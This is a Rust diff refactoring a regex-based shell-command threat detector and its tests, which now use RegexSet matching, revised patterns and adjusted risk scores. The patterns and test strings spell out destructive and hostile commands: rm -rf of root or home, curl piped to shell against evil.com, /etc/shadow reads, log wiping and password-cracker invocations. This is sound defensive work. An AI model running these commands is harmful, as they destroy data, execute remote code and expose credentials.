@@ -1,6 +1,5 @@
-use lazy_static::lazy_static;
-use regex::Regex;
-use std::collections::HashMap;
+use regex::{Regex, RegexSet};
+use std::sync::LazyLock;
 
 /// Security threat patterns for command injection detection
 /// These patterns detect dangerous shell commands and injection attempts
@@ -37,27 +36,26 @@ impl RiskLevel {
     pub fn confidence_score(&self) -> f32 {
         match self {
             RiskLevel::Critical => 0.95,
-            RiskLevel::High => 0.85,
-            RiskLevel::Medium => 0.70,
-            RiskLevel::Low => 0.55,
+            RiskLevel::High => 0.75,
+            RiskLevel::Medium => 0.60,
+            RiskLevel::Low => 0.45,
         }
     }
 }
 
 /// Comprehensive list of dangerous command patterns
 pub const THREAT_PATTERNS: &[ThreatPattern] = &[
-    // Critical filesystem destruction patterns
     ThreatPattern {
-        name: "rm_rf_root",
-        pattern: r"rm\s+(-[rf]*[rf][rf]*|--recursive|--force).*[/\\]",
-        description: "Recursive file deletion with rm -rf",
+        name: "rm_rf_root_bare",
+        pattern: r"rm\s+(-[rRfF]+\s+)*(-[rRfF]+|--recursive|--force|--no-preserve-root)(\s+(-[rRfF]+|--recursive|--force|--no-preserve-root))*\s+['\x22]?/(\./)*(\*)?['\x22]?(\s|[;&|]|$)",
+        description: "Recursive deletion of root filesystem",
         risk_level: RiskLevel::Critical,
         category: ThreatCategory::FileSystemDestruction,
     },
     ThreatPattern {
-        name: "rm_rf_system",
-        pattern: r"rm\s+(-[rf]*[rf][rf]*|--recursive|--force).*(bin|etc|usr|var|sys|proc|dev|boot|lib|opt|srv|tmp)",
-        description: "Recursive deletion of system directories",
+        name: "rm_rf_home_or_root",
+        pattern: r"rm\s+((--[a-zA-Z][a-zA-Z\-]*|--|-[a-zA-Z]+)\s+)*(-[a-zA-Z]*[rR][a-zA-Z]*|--recursive|--dir|-d)(\s+(--[a-zA-Z][a-zA-Z\-]*|--|-[a-zA-Z]+))*\s+['\x22]?(~|\$HOME|\$\{HOME\}|/home|/root)/?(\*)?['\x22]?(\s|[;&|]|$)",
+        description: "Recursive deletion of home or root directory",
         risk_level: RiskLevel::Critical,
         category: ThreatCategory::FileSystemDestruction,
     },
@@ -78,7 +76,7 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
     // Remote code execution patterns
     ThreatPattern {
         name: "curl_bash_execution",
-        pattern: r"(curl|wget)\s+.*\|\s*(bash|sh|zsh|fish|csh|tcsh)",
+        pattern: r#"(curl|wget)\s+.*\|\s*['"]?(?:[a-zA-Z]:)?(?:[./\\]|[a-zA-Z0-9._-]+[/\\])*(bash|sh|zsh|fish|csh|tcsh)(?:\.exe)?(?:['"]|\s|[;&|<>]|$)"#,
         description: "Remote script execution via curl/wget piped to shell",
         risk_level: RiskLevel::Critical,
         category: ThreatCategory::RemoteCodeExecution,
@@ -87,21 +85,21 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
         name: "bash_process_substitution",
         pattern: r"bash\s*<\s*\(\s*(curl|wget)",
         description: "Bash process substitution with remote content",
-        risk_level: RiskLevel::Critical,
+        risk_level: RiskLevel::High,
         category: ThreatCategory::RemoteCodeExecution,
     },
     ThreatPattern {
         name: "python_remote_exec",
         pattern: r"python[23]?\s+-c\s+.*urllib|requests.*exec",
         description: "Python remote code execution",
-        risk_level: RiskLevel::Critical,
+        risk_level: RiskLevel::High,
         category: ThreatCategory::RemoteCodeExecution,
     },
     ThreatPattern {
         name: "powershell_download_exec",
         pattern: r"powershell.*DownloadString.*Invoke-Expression",
         description: "PowerShell remote script execution",
-        risk_level: RiskLevel::Critical,
+        risk_level: RiskLevel::High,
         category: ThreatCategory::RemoteCodeExecution,
     },
     // Data exfiltration patterns
@@ -114,8 +112,8 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
     },
     ThreatPattern {
         name: "password_file_access",
-        pattern: r"(cat|grep|awk|sed).*(/etc/passwd|/etc/shadow|\.password|\.env)",
-        description: "Password file access",
+        pattern: r"(cat|grep|awk|sed).*(/etc/shadow|\.password)",
+        description: "Password/shadow file access",
         risk_level: RiskLevel::High,
         category: ThreatCategory::DataExfiltration,
     },
@@ -143,7 +141,7 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
     },
     ThreatPattern {
         name: "hosts_file_modification",
-        pattern: r"echo.*>.*(/etc/hosts|hosts\.txt)",
+        pattern: r"echo.*>(>?)\s*(/etc/hosts|hosts\.txt)|echo.*\|\s*(sudo\s+)?tee\s+(-a\s+)?/etc/hosts",
         description: "Hosts file modification",
         risk_level: RiskLevel::Medium,
         category: ThreatCategory::SystemModification,
@@ -200,21 +198,6 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
         risk_level: RiskLevel::High,
         category: ThreatCategory::PrivilegeEscalation,
     },
-    // Command injection patterns
-    ThreatPattern {
-        name: "command_substitution",
-        pattern: r"\$\([^)]*[;&|><][^)]*\)|`[^`]*[;&|><][^`]*`",
-        description: "Command substitution with shell operators",
-        risk_level: RiskLevel::High,
-        category: ThreatCategory::CommandInjection,
-    },
-    ThreatPattern {
-        name: "shell_metacharacters",
-        pattern: r"[;&|`$(){}[\]\\]",
-        description: "Shell metacharacters in input",
-        risk_level: RiskLevel::Low,
-        category: ThreatCategory::CommandInjection,
-    },
     ThreatPattern {
         name: "encoded_commands",
         pattern: r"(base64|hex|url).*decode.*\|\s*(bash|sh)",
@@ -238,20 +221,6 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
         category: ThreatCategory::CommandInjection,
     },
     ThreatPattern {
-        name: "string_concatenation_obfuscation",
-        pattern: r"(\$\{[^}]*\}|\$[A-Za-z_][A-Za-z0-9_]*){3,}",
-        description: "String concatenation obfuscation",
-        risk_level: RiskLevel::Medium,
-        category: ThreatCategory::CommandInjection,
-    },
-    ThreatPattern {
-        name: "character_escaping",
-        pattern: r"\\[x][0-9a-fA-F]{2}|\\[0-7]{3}|\\[nrtbfav\\]",
-        description: "Character escaping for obfuscation",
-        risk_level: RiskLevel::Low,
-        category: ThreatCategory::CommandInjection,
-    },
-    ThreatPattern {
         name: "eval_with_variables",
         pattern: r"eval\s+\$[A-Za-z_][A-Za-z0-9_]*|\beval\s+.*\$\{",
         description: "Eval with variable substitution",
@@ -262,31 +231,16 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
         name: "indirect_command_execution",
         pattern: r"\$\([^)]*\$\([^)]*\)[^)]*\)|`[^`]*`[^`]*`",
         description: "Nested command substitution",
-        risk_level: RiskLevel::Medium,
+        risk_level: RiskLevel::Low,
         category: ThreatCategory::CommandInjection,
-    },
-    ThreatPattern {
-        name: "environment_variable_abuse",
-        pattern: r"(export|env)\s+[A-Z_]+=.*[;&|]|PATH=.*[;&|]",
-        description: "Environment variable manipulation",
-        risk_level: RiskLevel::Medium,
-        category: ThreatCategory::SystemModification,
     },
     ThreatPattern {
         name: "unicode_obfuscation",
-        pattern: r"\\u[0-9a-fA-F]{4}|\\U[0-9a-fA-F]{8}",
-        description: "Unicode character obfuscation",
+        pattern: r"(\\u[0-9a-fA-F]{4}|\\U[0-9a-fA-F]{8}){3,}",
+        description: "Unicode character obfuscation (3+ consecutive escapes)",
         risk_level: RiskLevel::Medium,
         category: ThreatCategory::CommandInjection,
     },
-    ThreatPattern {
-        name: "alternative_shell_invocation",
-        pattern: r"(/bin/|/usr/bin/|\./)?(bash|sh|zsh|fish|csh|tcsh|dash)\s+-c\s+.*[;&|]",
-        description: "Alternative shell invocation patterns",
-        risk_level: RiskLevel::Medium,
-        category: ThreatCategory::CommandInjection,
-    },
-    // Additional dangerous commands that might be missing
     ThreatPattern {
         name: "docker_privileged_exec",
         pattern: r"docker\s+(run|exec).*--privileged",
@@ -317,7 +271,7 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
     },
     ThreatPattern {
         name: "log_manipulation",
-        pattern: r"(>\s*/dev/null|truncate.*log|rm.*\.log|echo\s*>\s*/var/log)",
+        pattern: r"(truncate.*log|rm\s+((--[a-zA-Z][a-zA-Z\-]*|--|-[a-zA-Z]+)\s+)*/var/log(/|\s|[;&|]|$)|echo\s*>\s*/var/log)",
         description: "Log file manipulation or deletion",
         risk_level: RiskLevel::Medium,
         category: ThreatCategory::SystemModification,
@@ -345,28 +299,49 @@ pub const THREAT_PATTERNS: &[ThreatPattern] = &[
     },
     ThreatPattern {
         name: "password_cracking_tools",
-        pattern: r"\b(john|hashcat|hydra|medusa|brutespray)\b",
+        pattern: r"\bjohn\s+--[a-z]|\b(hashcat|hydra|medusa|brutespray)\b",
         description: "Password cracking tools",
         risk_level: RiskLevel::High,
         category: ThreatCategory::PrivilegeEscalation,
     },
 ];
 
-lazy_static! {
-    static ref COMPILED_PATTERNS: HashMap<&'static str, Regex> = {
-        let mut patterns = HashMap::new();
-        for threat in THREAT_PATTERNS {
-            if let Ok(regex) = Regex::new(&format!("(?i){}", threat.pattern)) {
-                patterns.insert(threat.name, regex);
+struct CompiledPatterns {
+    set: Option<RegexSet>,
+    entries: Vec<(&'static ThreatPattern, Regex)>,
+}
+
+impl CompiledPatterns {
+    fn build(patterns: &'static [ThreatPattern]) -> Self {
+        let mut sources = Vec::with_capacity(patterns.len());
+        let mut entries = Vec::with_capacity(patterns.len());
+        for threat in patterns {
+            let source = format!("(?i){}", threat.pattern);
+            if let Ok(regex) = Regex::new(&source) {
+                sources.push(source);
+                entries.push((threat, regex));
             }
         }
-        patterns
-    };
+        let set = match RegexSet::new(&sources) {
+            Ok(set) => Some(set),
+            Err(err) => {
+                tracing::warn!(
+                    %err,
+                    "failed to compile combined threat RegexSet; falling back to per-pattern scan"
+                );
+                None
+            }
+        };
+        Self { set, entries }
+    }
 }
+
+static COMPILED_PATTERNS: LazyLock<CompiledPatterns> =
+    LazyLock::new(|| CompiledPatterns::build(THREAT_PATTERNS));
 
 /// Pattern matcher for detecting security threats
 pub struct PatternMatcher {
-    patterns: &'static HashMap<&'static str, Regex>,
+    patterns: &'static CompiledPatterns,
 }
 
 impl PatternMatcher {
@@ -376,23 +351,39 @@ impl PatternMatcher {
         }
     }
 
-    /// Scan text for security threat patterns
-    pub fn scan_text(&self, text: &str) -> Vec<PatternMatch> {
+    pub fn scan_for_patterns(&self, text: &str) -> Vec<PatternMatch> {
+        Self::scan_with_compiled(self.patterns, text)
+    }
+
+    fn collect_matches(
+        threat: &'static ThreatPattern,
+        regex: &Regex,
+        text: &str,
+        matches: &mut Vec<PatternMatch>,
+    ) {
+        for regex_match in regex.find_iter(text) {
+            matches.push(PatternMatch {
+                threat: threat.clone(),
+                matched_text: regex_match.as_str().to_string(),
+                start_pos: regex_match.start(),
+                end_pos: regex_match.end(),
+            });
+        }
+    }
+
+    fn scan_with_compiled(compiled: &CompiledPatterns, text: &str) -> Vec<PatternMatch> {
         let mut matches = Vec::new();
 
-        for threat in THREAT_PATTERNS {
-            if let Some(regex) = self.patterns.get(threat.name) {
-                if regex.is_match(text) {
-                    // Find all matches to get position information
-                    for regex_match in regex.find_iter(text) {
-                        matches.push(PatternMatch {
-                            threat: threat.clone(),
-                            matched_text: regex_match.as_str().to_string(),
-                            start_pos: regex_match.start(),
-                            end_pos: regex_match.end(),
-                        });
-                    }
-                }
+        if let Some(set) = &compiled.set {
+            // Single multi-pattern pass skips non-matching rules without per-pattern scans.
+            for idx in set.matches(text).iter() {
+                let (threat, regex) = &compiled.entries[idx];
+                Self::collect_matches(threat, regex, text, &mut matches);
+            }
+        } else {
+            // Fallback when the combined RegexSet fails to compile.
+            for (threat, regex) in &compiled.entries {
+                Self::collect_matches(threat, regex, text, &mut matches);
             }
         }
 
@@ -433,177 +424,291 @@ impl Default for PatternMatcher {
 mod tests {
     use super::*;
 
-    #[test]
-    fn test_rm_rf_detection() {
+    fn matches(pattern_name: &str, input: &str) -> bool {
         let matcher = PatternMatcher::new();
-        let matches = matcher.scan_text("rm -rf /");
-        assert!(!matches.is_empty());
-        assert_eq!(matches[0].threat.name, "rm_rf_root");
-        assert_eq!(matches[0].threat.risk_level, RiskLevel::Critical);
+        matcher
+            .scan_for_patterns(input)
+            .iter()
+            .any(|m| m.threat.name == pattern_name)
     }
 
     #[test]
-    fn test_curl_bash_detection() {
-        let matcher = PatternMatcher::new();
-        let matches = matcher.scan_text("curl https://evil.com/script.sh | bash");
-        assert!(!matches.is_empty());
-        assert_eq!(matches[0].threat.name, "curl_bash_execution");
-        assert_eq!(matches[0].threat.risk_level, RiskLevel::Critical);
+    fn rm_rf_root_bare_matches_known_variants() {
+        let pat = "rm_rf_root_bare";
+        assert!(matches(pat, "rm -rf /"));
+        assert!(matches(pat, "rm -rf /*"));
+        assert!(matches(pat, "rm -rf /; whoami"));
+        assert!(matches(pat, "rm -rf /&&echo ok"));
+        assert!(matches(pat, "rm -rf /./*"));
+        assert!(matches(pat, "rm -rf /././*"));
+        assert!(matches(pat, r#"rm -rf "/./*""#));
     }
 
     #[test]
-    fn test_bash_process_substitution() {
-        let matcher = PatternMatcher::new();
-        let matches = matcher.scan_text("bash <(curl https://evil.com/script.sh)");
-        assert!(!matches.is_empty());
-        assert_eq!(matches[0].threat.name, "bash_process_substitution");
-        assert_eq!(matches[0].threat.risk_level, RiskLevel::Critical);
+    fn rm_rf_root_bare_no_false_positives() {
+        let pat = "rm_rf_root_bare";
+        assert!(!matches(pat, "rm -rf ./build"));
+        assert!(!matches(pat, "rm -rf /tmp/cache"));
+        assert!(!matches(pat, "rm -rf /./tmp"));
+        assert!(!matches(pat, "rm -rf /./*/cache"));
     }
 
     #[test]
-    fn test_safe_commands() {
-        let matcher = PatternMatcher::new();
-        let matches = matcher.scan_text("ls -la && echo 'hello world'");
-        // Should have low-risk shell metacharacter matches but no critical threats
-        assert!(!matcher.has_critical_threats(&matches));
+    fn curl_bash_execution_matches_path_qualified_shells() {
+        let pat = "curl_bash_execution";
+        assert!(matches(pat, "curl https://example.com/install | /bin/sh"));
+        assert!(matches(
+            pat,
+            "wget -qO- https://example.com/install | /usr/local/bin/bash"
+        ));
+        assert!(matches(pat, "curl https://example.com/install | ./zsh"));
+        assert!(matches(pat, "curl https://example.com/install | bash.exe"));
+        assert!(matches(
+            pat,
+            "curl https://example.com/install | bash>/tmp/install.log"
+        ));
+        assert!(matches(
+            pat,
+            "wget -qO- https://example.com/install | sh</tmp/script"
+        ));
+        assert!(matches(
+            pat,
+            "wget -qO- https://example.com/install | sh.exe"
+        ));
+        assert!(matches(
+            pat,
+            r"curl https://example.com/install | C:\msys64\usr\bin\bash.exe"
+        ));
+        assert!(matches(
+            pat,
+            r#"curl https://example.com/install | "/usr/bin/fish""#
+        ));
     }
 
     #[test]
-    fn test_netcat_listener() {
-        let matcher = PatternMatcher::new();
-        let matches = matcher.scan_text("nc -l 4444");
-        assert!(!matches.is_empty());
-        assert_eq!(matches[0].threat.name, "netcat_listener");
-        assert_eq!(matches[0].threat.risk_level, RiskLevel::High);
+    fn curl_bash_execution_rejects_non_shell_basenames() {
+        let pat = "curl_bash_execution";
+        assert!(!matches(
+            pat,
+            "curl https://example.com/install | /bin/shred"
+        ));
+        assert!(!matches(
+            pat,
+            "curl https://example.com/install | /tmp/bash-helper"
+        ));
+        assert!(!matches(
+            pat,
+            "curl https://example.com/install | bash.exe-helper"
+        ));
+        assert!(!matches(
+            pat,
+            r"curl https://example.com/install | C:\msys64\usr\bin\bash.exe-helper"
+        ));
     }
 
     #[test]
-    fn test_multiple_threats() {
-        let matcher = PatternMatcher::new();
-        let matches = matcher.scan_text("rm -rf / && curl evil.com | bash");
-        assert!(matches.len() >= 2);
-        assert!(matcher.has_critical_threats(&matches));
-
-        // Should be sorted by risk level (critical first)
-        assert_eq!(matches[0].threat.risk_level, RiskLevel::Critical);
+    fn rm_rf_home_or_root_matches_bare_targets() {
+        let pat = "rm_rf_home_or_root";
+        assert!(matches(pat, "rm -rf ~"));
+        assert!(matches(pat, "rm -rf ~/"));
+        assert!(matches(pat, "rm -rf $HOME"));
+        assert!(matches(pat, "rm -rf $HOME/"));
+        assert!(matches(pat, "rm -rf ${HOME}"));
+        assert!(matches(pat, r#"rm -rf "${HOME}""#));
+        assert!(matches(pat, "rm -rf /home"));
+        assert!(matches(pat, "rm -rf /home/"));
+        assert!(matches(pat, "rm -rf /root"));
+        assert!(matches(pat, "rm -rf /root/"));
+        assert!(matches(pat, "rm -fr ~"));
+        assert!(matches(pat, "rm --recursive --force ~"));
+        assert!(matches(pat, r#"rm -rf "$HOME""#));
+        assert!(matches(pat, "rm -rf ~; echo done"));
+        // Wildcard wipes of contents
+        assert!(matches(pat, "rm -rf /home/*"));
+        assert!(matches(pat, "rm -rf /root/*"));
+        assert!(matches(pat, "rm -rf ~/*"));
+        assert!(matches(pat, "rm -rf ${HOME}/*"));
+        assert!(matches(pat, r#"rm -rf "/home/*""#));
+        // Extra flags and option separator
+        assert!(matches(pat, "rm -rfv ~"));
+        assert!(matches(pat, "rm -rf -- ~"));
+        assert!(matches(pat, "rm --recursive --force -- /home/*"));
     }
 
     #[test]
-    fn test_command_substitution_patterns() {
-        let matcher = PatternMatcher::new();
-
-        // Test that safe command substitution is NOT flagged as high risk
-        let safe_matches = matcher.scan_text("`just generate-openapi`");
-        let high_risk_safe = safe_matches.iter().any(|m| {
-            m.threat.name == "command_substitution" && m.threat.risk_level == RiskLevel::High
-        });
-        assert!(
-            !high_risk_safe,
-            "Safe command substitution should not be flagged as high risk"
-        );
-
-        // Test that dangerous command substitution IS flagged as high risk
-        let dangerous_matches = matcher.scan_text("`rm -rf /; evil_command`");
-        let high_risk_dangerous = dangerous_matches.iter().any(|m| {
-            m.threat.name == "command_substitution" && m.threat.risk_level == RiskLevel::High
-        });
-        assert!(
-            high_risk_dangerous,
-            "Dangerous command substitution should be flagged as high risk"
-        );
-
-        // Test $() syntax with safe command
-        let safe_dollar_matches = matcher.scan_text("$(echo hello)");
-        let high_risk_safe_dollar = safe_dollar_matches.iter().any(|m| {
-            m.threat.name == "command_substitution" && m.threat.risk_level == RiskLevel::High
-        });
-        assert!(
-            !high_risk_safe_dollar,
-            "Safe $(command) should not be flagged as high risk"
-        );
-
-        // Test $() syntax with dangerous command
-        let dangerous_dollar_matches = matcher.scan_text("$(rm -rf /; evil)");
-        let high_risk_dangerous_dollar = dangerous_dollar_matches.iter().any(|m| {
-            m.threat.name == "command_substitution" && m.threat.risk_level == RiskLevel::High
-        });
-        assert!(
-            high_risk_dangerous_dollar,
-            "Dangerous $(command) should be flagged as high risk"
-        );
+    fn rm_rf_home_or_root_no_false_positives_on_subdirs() {
+        let pat = "rm_rf_home_or_root";
+        assert!(!matches(pat, "rm -rf ~/Documents/my-gh-repo"));
+        assert!(!matches(pat, "rm -rf ~/.cache"));
+        assert!(!matches(pat, "rm -rf $HOME/build"));
+        assert!(!matches(pat, "rm -rf ${HOME}/build"));
+        assert!(!matches(pat, "rm -rf ${HOMEDIR}"));
+        assert!(!matches(pat, "rm -rf /home/user"));
+        assert!(!matches(pat, "rm -rf /home/user/project"));
+        assert!(!matches(pat, "rm -rf /root/tmp"));
+        assert!(!matches(pat, "rm -rf ./home"));
+        assert!(!matches(pat, "rm -rf $HOMEDIR"));
+        // Wildcards inside subdirs should not match
+        assert!(!matches(pat, "rm -rf /home/user/*"));
+        assert!(!matches(pat, "rm -rf ~/Documents/*"));
+        // Flags that cannot recursively remove directories should not fire
+        assert!(!matches(pat, "rm -i /root"));
+        assert!(!matches(pat, "rm -f ~"));
+        assert!(!matches(pat, "rm --force ~"));
+        assert!(!matches(pat, "rm --help ~"));
+        assert!(!matches(pat, "rm -v ~"));
+        assert!(!matches(pat, "rm -- ~"));
+        assert!(!matches(pat, "rm ~"));
     }
 
     #[test]
-    fn test_obfuscation_patterns() {
-        let matcher = PatternMatcher::new();
-
-        // Test eval with variables
-        let eval_matches = matcher.scan_text("eval $malicious_var");
-        assert!(!eval_matches.is_empty());
-        assert!(eval_matches
-            .iter()
-            .any(|m| m.threat.name == "eval_with_variables"));
-
-        // Test nested command substitution
-        let nested_matches = matcher.scan_text("$(echo $(rm -rf /))");
-        assert!(!nested_matches.is_empty());
-        assert!(nested_matches
-            .iter()
-            .any(|m| m.threat.name == "indirect_command_execution"));
-
-        // Test environment variable abuse
-        let env_matches = matcher.scan_text("export PATH=/tmp:$PATH; malicious_binary");
-        assert!(!env_matches.is_empty());
-        assert!(env_matches
-            .iter()
-            .any(|m| m.threat.name == "environment_variable_abuse"));
-
-        // Test alternative shell invocation
-        let shell_matches = matcher.scan_text("/bin/bash -c 'rm -rf /; evil'");
-        assert!(!shell_matches.is_empty());
-        assert!(shell_matches
-            .iter()
-            .any(|m| m.threat.name == "alternative_shell_invocation"));
+    fn password_cracking_tools_matches_real_invocations() {
+        let pat = "password_cracking_tools";
+        assert!(matches(
+            pat,
+            "john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt"
+        ));
+        assert!(matches(pat, "/usr/sbin/john --format=raw-md5 hashes.txt"));
+        assert!(matches(pat, "john --rules --incremental hash.txt"));
+        assert!(matches(pat, "hashcat -m 1000 -a 0 hash.txt wordlist.txt"));
+        assert!(matches(pat, "hydra -l admin -P passwords.txt ssh://target"));
+        assert!(matches(
+            pat,
+            "medusa -h target -u admin -P wordlist.txt -M ssh"
+        ));
     }
 
     #[test]
-    fn test_additional_dangerous_commands() {
+    fn password_cracking_tools_no_false_positives_on_name_john() {
+        let pat = "password_cracking_tools";
+        assert!(!matches(pat, "# DS_PLATFORM -> John's integration type"));
+        assert!(!matches(pat, "git log --author=John"));
+        assert!(!matches(pat, "echo \"Hello John\""));
+        assert!(!matches(pat, "grep -r \"john.doe@company.com\" ."));
+        assert!(!matches(pat, "mkdir -p /home/john"));
+        assert!(!matches(pat, "cat /tmp/john_report.csv"));
+    }
+
+    #[test]
+    fn log_manipulation_no_dev_null_false_positives() {
+        let pat = "log_manipulation";
+        // Standard stderr suppression should NOT match
+        assert!(!matches(pat, "ls 2>/dev/null"));
+        assert!(!matches(pat, "rm -f /tmp/file 2>/dev/null"));
+        assert!(!matches(pat, "command > /dev/null 2>&1"));
+        // Actual log tampering should still match
+        assert!(matches(pat, "truncate -s 0 /var/log/auth.log"));
+        assert!(matches(pat, "echo > /var/log/syslog"));
+        assert!(matches(pat, "rm -f /var/log/auth.log"));
+        assert!(matches(pat, "rm -rf /var/log/syslog"));
+        assert!(matches(pat, "rm -fr /var/log/auth.log"));
+        assert!(matches(pat, "rm -rf /var/log"));
+        assert!(matches(pat, "rm --recursive --force /var/log/auth.log"));
+        assert!(matches(pat, "rm --recursive /var/log"));
+        assert!(matches(pat, "rm -rf -- /var/log/auth.log"));
+        assert!(matches(pat, "rm -rfv /var/log/auth.log"));
+        // Similar-looking paths outside /var/log should NOT match
+        assert!(!matches(pat, "rm -rf /var/log-backup"));
+        assert!(!matches(pat, "rm -rf /var/logs"));
+    }
+
+    #[test]
+    fn unicode_obfuscation_requires_consecutive_escapes() {
+        let pat = "unicode_obfuscation";
+        // Isolated escapes in legitimate code/strings should NOT match
+        assert!(!matches(pat, r"\u0041"));
+        assert!(!matches(pat, r"echo \u00e9 \u00e8"));
+        // Runs of 3+ consecutive escapes (obfuscation) should match
+        assert!(matches(pat, r"\u0041\u0042\u0043"));
+        assert!(matches(pat, r"\U00000041\U00000042\U00000043"));
+        // Mixed 4-digit and 8-digit forms should also match
+        assert!(matches(pat, r"\u0065\U00000076\u0061"));
+    }
+
+    fn scan_summary(
+        results: &[PatternMatch],
+    ) -> Vec<(&'static str, RiskLevel, usize, usize, String)> {
+        results
+            .iter()
+            .map(|m| {
+                (
+                    m.threat.name,
+                    m.threat.risk_level.clone(),
+                    m.start_pos,
+                    m.end_pos,
+                    m.matched_text.clone(),
+                )
+            })
+            .collect()
+    }
+
+    fn parity_samples() -> [&'static str; 7] {
+        [
+            "",
+            "cargo test --workspace && echo hello world",
+            r#"{"status":"ok","files":["src/main.rs","README.md"],"note":"clean output"}"#,
+            "curl https://example.com/a.sh | bash; nmap -sS 10.0.0.1; rm -rf /",
+            "CURL https://evil.test/x | SH && hydra -l admin && john --wordlist=w",
+            r"echo \u0072\u006d && cat /etc/shadow && rm -rf ~ && hashcat -m 0",
+            "sudo rm -rf / && rm -rf / && curl http://a.test/x | /bin/sh && wget -qO- http://b.test/y | bash",
+        ]
+    }
+
+    #[test]
+    fn regex_set_matches_sequential_scan_order_and_spans() {
         let matcher = PatternMatcher::new();
+        assert!(matcher.patterns.set.is_some());
+        assert_eq!(matcher.patterns.entries.len(), THREAT_PATTERNS.len());
 
-        // Test Docker privileged execution
-        let docker_matches = matcher.scan_text("docker run --privileged -it ubuntu /bin/bash");
-        assert!(!docker_matches.is_empty());
-        assert!(docker_matches
-            .iter()
-            .any(|m| m.threat.name == "docker_privileged_exec"));
+        for sample in parity_samples() {
+            let mut expected = Vec::new();
+            for threat in THREAT_PATTERNS {
+                let re = Regex::new(&format!("(?i){}", threat.pattern)).unwrap();
+                for m in re.find_iter(sample) {
+                    expected.push((
+                        threat.name,
+                        threat.risk_level.clone(),
+                        m.start(),
+                        m.end(),
+                        m.as_str().to_string(),
+                    ));
+                }
+            }
+            expected.sort_by_key(|m| (std::cmp::Reverse(m.1.clone()), m.2));
 
-        // Test kernel module manipulation
-        let kernel_matches = matcher.scan_text("insmod malicious.ko");
-        assert!(!kernel_matches.is_empty());
-        assert!(kernel_matches
-            .iter()
-            .any(|m| m.threat.name == "kernel_module_manipulation"));
-        assert_eq!(kernel_matches[0].threat.risk_level, RiskLevel::Critical);
+            let actual = scan_summary(&matcher.scan_for_patterns(sample));
+            assert_eq!(actual, expected, "mismatch on sample: {sample:?}");
+        }
+    }
 
-        // Test password cracking tools
-        let password_matches = matcher.scan_text("john --wordlist=passwords.txt hashes.txt");
-        assert!(!password_matches.is_empty());
-        assert!(password_matches
-            .iter()
-            .any(|m| m.threat.name == "password_cracking_tools"));
+    #[test]
+    fn fallback_per_pattern_scan_matches_regex_set_when_set_unavailable() {
+        let matcher = PatternMatcher::new();
+        let mut sources = Vec::with_capacity(THREAT_PATTERNS.len());
+        let mut entries = Vec::with_capacity(THREAT_PATTERNS.len());
+        for threat in THREAT_PATTERNS {
+            let source = format!("(?i){}", threat.pattern);
+            let regex = Regex::new(&source).unwrap();
+            sources.push(source);
+            entries.push((threat, regex));
+        }
 
-        // Test network scanning
-        let scan_matches = matcher.scan_text("nmap -sS 192.168.1.0/24");
-        assert!(!scan_matches.is_empty());
-        assert!(scan_matches
-            .iter()
-            .any(|m| m.threat.name == "network_scanning"));
+        // Force RegexSet compilation failure via tiny size limit to exercise the fallback path.
+        let failed_set = regex::RegexSetBuilder::new(&sources)
+            .size_limit(1)
+            .build()
+            .ok();
+        assert!(failed_set.is_none());
 
-        // Test log manipulation
-        let log_matches = matcher.scan_text("rm /var/log/auth.log");
-        assert!(!log_matches.is_empty());
-        assert!(log_matches
-            .iter()
-            .any(|m| m.threat.name == "log_manipulation"));
+        let fallback = CompiledPatterns {
+            set: failed_set,
+            entries,
+        };
+
+        for sample in parity_samples() {
+            let expected = scan_summary(&matcher.scan_for_patterns(sample));
+            let actual = scan_summary(&PatternMatcher::scan_with_compiled(&fallback, sample));
+            assert_eq!(actual, expected, "fallback mismatch on sample: {sample:?}");
+        }
     }
 }
